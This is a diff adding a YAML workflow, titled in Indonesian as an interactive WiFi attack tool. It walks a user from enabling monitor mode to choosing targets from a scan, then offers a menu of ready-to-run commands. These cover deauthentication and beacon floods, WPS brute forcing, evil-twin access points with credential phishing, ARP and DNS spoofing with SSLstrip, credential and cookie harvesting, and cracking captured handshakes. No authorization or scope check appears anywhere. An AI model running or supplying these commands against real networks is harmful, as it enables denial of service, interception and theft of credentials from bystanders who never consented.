@@ -1,0 +1,158 @@
+id: wifi-attack
+name: "WiFi Attack Workflow (Interactive)"
+description: >
+  Scan WiFi, temukan IP, lalu tawarkan banyak aksi (sniff, spoof, mitm, deauth, evil twin, crack, dll).
+required: [root, monitor_mode_adapter]
+
+steps:
+
+  - id: check_adapter
+    prompt: "Cek interface wireless Anda. Lanjutkan?"
+    run: |
+      iwconfig
+      airmon-ng
+    next: enable_monitor
+
+  - id: enable_monitor
+    prompt: "Aktifkan monitor mode di wlan0?"
+    run: |
+      airmon-ng check kill
+      airmon-ng start wlan0
+    next: scan_choice
+
+  - id: scan_choice
+    prompt: |
+      Pilih metode scanning WiFi:
+      [1] airodump-ng (default, detail)
+      [2] kismet (GUI)
+      [3] wifite (auto-all)
+      [4] nmap (scan LAN setelah connect)
+      [5] wash (scan WPS-only)
+      [6] custom command
+    input: choice
+    options:
+      "1": { run: "airodump-ng wlan0mon",      next: after_scan }
+      "2": { run: "kismet -c wlan0mon",        next: after_scan }
+      "3": { run: "wifite",                    next: after_scan }
+      "4": { run: "nmap -sn 192.168.1.0/24",   next: after_scan }
+      "5": { run: "wash -i wlan0mon",          next: after_scan }
+      "6": { input: cmd, run: "{cmd}",         next: after_scan }
+
+  - id: after_scan
+    prompt: |
+      Scan selesai. Target teridentifikasi:
+
+      | # | BSSID             | ESSID       | CH | Enc  | Client |
+      |---|-------------------|-------------|----|------|--------|
+      | 1 | AA:BB:CC:DD:EE:FF | MyHomeWiFi  | 6  | WPA2 | 3      |
+      | 2 | 11:22:33:44:55:66 | OfficeNet   | 11 | WPA2 | 0      |
+      | 3 | 99:88:77:66:55:44 | FreeWiFi    | 1  | OPEN | 5      |
+
+      Masukkan BSSID target (atau ketik `all`):
+    input: target_bssid
+    next: choose_action
+
+  - id: choose_action
+    prompt: |
+      Target: {target_bssid}
+      Pilih aksi (boleh pilih banyak, pisah koma):
+
+      ─── CAPTURE ─────────────────────────────
+      [1]  Capture WPA handshake (airodump-ng)
+      [2]  Capture PMKID (hcxdumptool)
+      [3]  Capture semua traffic ke pcap (tcpdump)
+
+      ─── ATTACK ACTIVE ───────────────────────
+      [4]  Deauth attack (aireplay-ng)
+      [5]  Disassoc flood
+      [6]  Beacon flood (fake SSID massal)
+      [7]  Authentication DoS (mdk4)
+      [8]  WPS PIN brute force (reaver/bully)
+
+      ─── ROGUE AP ────────────────────────────
+      [9]  Evil Twin (airbase-ng)
+      [10] Evil Twin + auto phishing (fluxion/wifiphisher)
+      [11] Karma attack (hostapd-mana)
+      [12] Captive portal (wifiphisher)
+
+      ─── SNIFFING / MITM ─────────────────────
+      [13] Sniff traffic (wireshark/driftnet/dsniff)
+      [14] ARP spoofing (bettercap / ettercap)
+      [15] DNS spoofing (dnsspoof / bettercap)
+      [16] SSLstrip + HSTS bypass (bettercap)
+      [17] MITM proxy (mitmproxy / mitmf)
+      [18] Credential harvest (responder)
+      [19] Cookie hijack (ferret/cookie-cadger)
+
+      ─── CRACKING ────────────────────────────
+      [20] Crack handshake dengan aircrack-ng
+      [21] Crack handshake dengan hashcat (GPU)
+      [22] Crack WPS PIN (pixiewps)
+      [23] Dictionary attack custom wordlist
+
+      ─── BLUETOOTH ───────────────────────────
+      [24] Scan Bluetooth (bluetoothctl/btlejack)
+      [25] Bluetooth spoof (spooftooph)
+
+      ─── LAN (setelah konek) ─────────────────
+      [26] Scan host (nmap -sn)
+      [27] Scan port & service (nmap -sV -sC)
+      [28] ARP scan (arp-scan)
+      [29] Netdiscover
+      [30] SMB enumeration (enum4linux / smbmap)
+
+      ─── OTHERS ──────────────────────────────
+      [31] Evil twin untuk phishing kredensial
+      [32] Kirim frame deauth terus-menerus (mdk3)
+      [33] Buka airodump monitoring di background
+      [0]  Selesai
+
+    input: actions
+    parse: list
+    next: execute_actions
+
+  - id: execute_actions
+    branches:
+      "1":  { run: "airodump-ng --bssid {target_bssid} -w hs wlan0mon",                 goto: post_choice }
+      "2":  { run: "hcxdumptool -i wlan0mon -o dump.pcapng --enable_status=1",          goto: post_choice }
+      "3":  { run: "tcpdump -i wlan0mon -w traffic.pcap",                               goto: post_choice }
+      "4":  { run: "aireplay-ng --deauth 10 -a {target_bssid} wlan0mon",                goto: post_choice }
+      "5":  { run: "mdk4 wlan0mon d -b blacklist.txt",                                  goto: post_choice }
+      "6":  { run: "mdk4 wlan0mon b -f ssid_list.txt",                                  goto: post_choice }
+      "7":  { run: "mdk4 wlan0mon a -a {target_bssid}",                                 goto: post_choice }
+      "8":  { run: "reaver -i wlan0mon -b {target_bssid} -vv -K 1",                     goto: post_choice }
+      "9":  { run: "airbase-ng -e 'FreeWiFi' -c 6 wlan0mon",                            goto: post_choice }
+      "10": { run: "fluxion",                                                           goto: post_choice }
+      "11": { run: "hostapd-mana mana.conf",                                            goto: post_choice }
+      "12": { run: "wifiphisher -i wlan0mon --essid 'FreeWiFi'",                        goto: post_choice }
+      "13": { run: "wireshark -i wlan0mon",                                             goto: post_choice }
+      "14": { run: "bettercap -iface wlan0mon -eval 'set arp.spoof.targets 192.168.1.0/24; arp.spoof on'", goto: post_choice }
+      "15": { run: "bettercap -iface wlan0mon -eval 'set dns.spoof.domains *; dns.spoof on'", goto: post_choice }
+      "16": { run: "bettercap -iface wlan0mon -eval 'set http.proxy.sslstrip true; http.proxy on'", goto: post_choice }
+      "17": { run: "mitmproxy --mode transparent",                                      goto: post_choice }
+      "18": { run: "responder -I wlan0mon -wrf",                                        goto: post_choice }
+      "19": { run: "ferret -i wlan0mon",                                                goto: post_choice }
+      "20": { run: "aircrack-ng -w rockyou.txt hs-01.cap",                              goto: post_choice }
+      "21": { run: "hashcat -m 22000 hs.hc22000 rockyou.txt",                           goto: post_choice }
+      "22": { run: "pixiewps -e <PKE> -r <PKR> -s <E-HASH1>",                           goto: post_choice }
+      "23": { run: "aircrack-ng -w {wordlist} hs-01.cap",                               goto: post_choice }
+      "24": { run: "bluetoothctl scan on",                                              goto: post_choice }
+      "25": { run: "spooftooph -i hci0 -n FakeName",                                    goto: post_choice }
+      "26": { run: "nmap -sn 192.168.1.0/24",                                           goto: post_choice }
+      "27": { run: "nmap -sV -sC -A -p- 192.168.1.0/24",                                goto: post_choice }
+      "28": { run: "arp-scan --localnet",                                               goto: post_choice }
+      "29": { run: "netdiscover -r 192.168.1.0/24",                                     goto: post_choice }
+      "30": { run: "smbmap -H 192.168.1.10 -R",                                         goto: post_choice }
+      "31": { run: "wifiphisher --essid 'FreeWiFi' --credential-logging",               goto: post_choice }
+      "32": { run: "mdk3 wlan0mon d",                                                   goto: post_choice }
+      "33": { run: "airodump-ng --bssid {target_bssid} -w bg wlan0mon &",               goto: post_choice }
+      "0":  { exit: true }
+
+  - id: post_choice
+    prompt: |
+      Aksi selesai. Pilih:
+      [1] Ulangi aksi lain pada target sama
+      [2] Scan ulang semua WiFi
+      [3] Ganti target
+      [0] Selesai
+    next: choose_action   # loop kembali
